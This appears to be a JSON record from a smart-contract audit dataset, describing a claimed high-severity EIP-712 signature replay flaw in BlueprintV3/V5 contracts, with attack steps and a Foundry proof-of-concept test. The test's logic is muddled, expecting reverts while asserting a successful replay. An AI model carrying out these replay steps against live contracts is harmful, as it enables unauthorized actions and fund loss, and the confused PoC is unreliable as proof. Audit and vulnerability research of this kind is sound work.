@@ -1,0 +1,44 @@
+{
+ "report_id": "232",
+ "claimed_severity": "High",
+ "title": "EIP-712 Domain Separation Misconfiguration Enables Replay Attacks",
+ "target_contracts": [
+  "BlueprintV5",
+  "EIP712",
+  "BlueprintV3"
+ ],
+ "target_functions": [
+  "createProjectIDAndProposalRequestWithSig",
+  "createProjectIDAndDeploymentRequestWithSig",
+  "getRequestProposalDigest",
+  "getRequestDeploymentDigest"
+ ],
+ "preconditions": [
+  "EIP-712 domain separator is initialized via __EIP712_init(SIGNING_DOMAIN, VERSION) without explicitly binding address(this)",
+  "Domain separator may be shared across multiple contracts or change over time (e.g. via upgrades, proxy changes, or setProtocol())",
+  "A legitimate user has signed an off-chain EIP-712 message for an action such as submitting a proposal or authorizing a deployment",
+  "Nonce tracking is missing or improperly implemented"
+ ],
+ "attacker_capabilities": [
+  "Obtain a valid user signature via social engineering, front-running, mempool/log monitoring, or shared signature use",
+  "Submit transactions to the contract with the replayed signature",
+  "Any EOA / external attacker"
+ ],
+ "attack_steps": [
+  "Attacker obtains a valid EIP-712 signature from a legitimate user for a proposal or deployment action",
+  "Attacker exploits the misconfigured/shared domain separator so the signature is valid in another contract or context",
+  "Attacker replays the signature in a transaction to the contract, which verifies it as valid",
+  "Attacker repeats the signature multiple times or across different project IDs/contracts to trigger duplicate or unauthorized actions"
+ ],
+ "claimed_impact": "Replay and cross-contract reuse of valid EIP-712 signatures enables repeated execution of critical functions, unauthorized actions, potential fund loss, and governance manipulation.",
+ "impact_type": "sig_replay",
+ "has_coded_poc": true,
+ "coded_poc": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.26;\n\nimport {Test, console} from \"forge-std/Test.sol\";\nimport {Vm} from \"forge-std/Vm.sol\";\nimport {BlueprintV3} from \"../src/BlueprintV3.sol\";\nimport {stdError} from \"forge-std/StdError.sol\";\nimport \"@openzeppelin/contracts-upgradeable/utils/cryptography/EIP712Upgradeable.sol\";\nimport \"@openzeppelin/contracts/utils/cryptography/ECDSA.sol\";\n\ncontract EIP712ReplayAttackPoC is Test, EIP712Upgradeable {\n    BlueprintV3 public blueprint;\n    uint256 public signerPrivateKey;\n    address public signerAddress;\n    bytes public signature;\n\n    function setUp() public {\n        blueprint = new BlueprintV3();\n        blueprint.initialize();\n\n        signerPrivateKey = 0xA11CE;\n        signerAddress = vm.addr(signerPrivateKey);\n    }\n\n    function test_EIP712ReplayAttackCon() public {\n        string memory base64RecParam = \"data:image/png;base64,testdata\";\n        string memory serverURL = \"https://example.com\";\n\n        /// ------------------- Step 1: Generate Signature for Proposal Request -------------------\n        bytes32 projectId1 = keccak256(abi.encodePacked(\"ReplayAttackTest1\"));\n        bytes32 digest1 = blueprint.getRequestProposalDigest(projectId1, base64RecParam, serverURL);\n        (uint8 v, bytes32 r, bytes32 s) = vm.sign(signerPrivateKey, digest1);\n        bytes memory signature1 = abi.encodePacked(r, s, v);\n\n        console.log(\"Generated Signature:\", uint256(r), uint256(s), uint256(v));\n\n        // Use the signature for the proposal request\n        bytes32 requestID1 = blueprint.createProjectIDAndProposalRequestWithSig(\n            projectId1,\n            base64RecParam,\n            serverURL,\n            signature1\n        );\n\n        console.log(\"First Request ID (Proposal):\", uint256(requestID1));\n\n        /// ------------------- Step 2: Replay the Signature for Deployment Request -------------------\n        bytes32 projectId2 = keccak256(abi.encodePacked(\"ReplayAttackTest2\"));\n\n        vm.expectRevert(\"Replay attack detected\"); // Expect this to fail if protection exists\n        bytes32 requestID2 = blueprint.createProjectIDAndDeploymentRequestWithSig(\n            projectId2,\n            base64RecParam,\n            serverURL,\n            signature1 // Reusing the same signature\n        );\n\n        console.log(\"Second Request ID (Deployment):\", uint256(requestID2));\n\n        /// ------------------- Step 3: Replay the Signature with Different Domain -------------------\n        bytes32 projectId3 = keccak256(abi.encodePacked(\"ReplayAttackTest3\"));\n        bytes32 digest3 = blueprint.getRequestDeploymentDigest(projectId3, base64RecParam, serverURL);\n\n        vm.expectRevert(\"Replay attack detected\"); // Expect this to fail if domain separation is enforced\n        bytes32 requestID3 = blueprint.createProjectIDAndProposalRequestWithSig(\n            projectId3,\n            base64RecParam,\n            serverURL,\n            signature1 // Reusing the same signature for a different project\n        );\n\n        console.log(\"Third Request ID (Reused Signature):\", uint256(requestID3));\n\n        assertNotEq(requestID1, requestID2, \"Replay attack was successful! Signature was reused!\");\n    }\n}",
+ "report_functions": [
+  "createProjectIDAndDeploymentRequestWithSig",
+  "createProjectIDAndProposalRequestWithSig",
+  "getRequestDeploymentDigest",
+  "getRequestProposalDigest",
+  "initialize"
+ ]
+}
